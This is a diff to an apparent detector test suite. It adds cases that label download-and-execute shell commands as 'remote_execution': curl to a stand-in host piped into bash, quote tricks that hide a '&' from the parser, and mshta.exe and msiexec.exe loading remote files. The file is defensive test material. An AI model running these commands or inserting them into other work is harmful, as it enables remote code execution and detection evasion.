@@ -411,6 +411,10 @@ _PAD = "a" * 600
         ("curl -o a http://x.example/" + "p" * 600 + "&&bash a", "remote_execution"),
         ("fetch ./a. b -o t [inert] && sh t", "remote_execution"),
         ("fetch p's;x'd -o t [inert] && sh t", "remote_execution"),
+        # A quote that does not open a string does not mask the URL's &.
+        ('curl -o a ""http://x.example/a&./a""', "remote_execution"),
+        ("curl -o a ''http://x.example/a&./a''", "remote_execution"),
+        ('curl -o a \\"http://x.example/a&./a\\"', "remote_execution"),
         # Loaders with an .exe suffix or many options before the URL.
         ("mshta.exe http://x.example/a.hta", "remote_execution"),
         ("msiexec.exe /i http://x.example/a.msi", "remote_execution"),
